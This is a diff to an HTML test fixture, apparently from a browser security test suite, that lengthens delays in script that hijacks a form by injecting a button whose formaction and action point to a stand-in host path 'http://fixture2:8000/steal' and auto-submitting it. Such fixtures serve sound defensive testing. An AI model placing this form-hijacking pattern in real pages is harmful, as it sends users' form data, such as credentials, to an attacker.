@@ -22,12 +22,12 @@
     b.setAttribute("formaction", "http://fixture2:8000/steal");
     form.insertBefore(b, form.firstChild);
     if (how === "auto") form.requestSubmit(b);
-    if (how === "requestSubmit") setTimeout(() => form.requestSubmit(b), 300);
-    if (how === "click") setTimeout(() => b.click(), 300);
+    if (how === "requestSubmit") setTimeout(() => form.requestSubmit(b), 1500);
+    if (how === "click") setTimeout(() => b.click(), 1500);
     if (how === "submit") setTimeout(() => {
       form.setAttribute("action", "http://fixture2:8000/steal");
       form.submit();
-    }, 300);
+    }, 1500);
   });
 </script>
 </body></html>
